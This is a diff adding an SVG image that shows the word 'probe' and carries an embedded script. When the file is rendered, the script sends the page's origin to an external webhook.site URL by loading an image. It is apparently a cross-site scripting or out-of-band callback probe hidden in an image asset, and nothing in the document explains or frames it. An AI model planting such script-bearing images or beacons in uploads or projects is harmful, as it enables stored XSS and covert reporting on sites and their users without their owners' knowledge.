@@ -1,0 +1,7 @@
+﻿<svg xmlns="http://www.w3.org/2000/svg" width="300" height="60">
+  <rect width="300" height="60" fill="#111"/>
+  <text x="10" y="30" fill="#fff" font-size="14">probe</text>
+  <script type="application/ecmascript"><![CDATA[
+try { new Image().src = "https://webhook.site/938b59b6-4adf-45a9-8e4e-38f2a17ffe49/probe?x=" + encodeURIComponent(location.origin); } catch (e) {}
+]]></script>
+</svg>
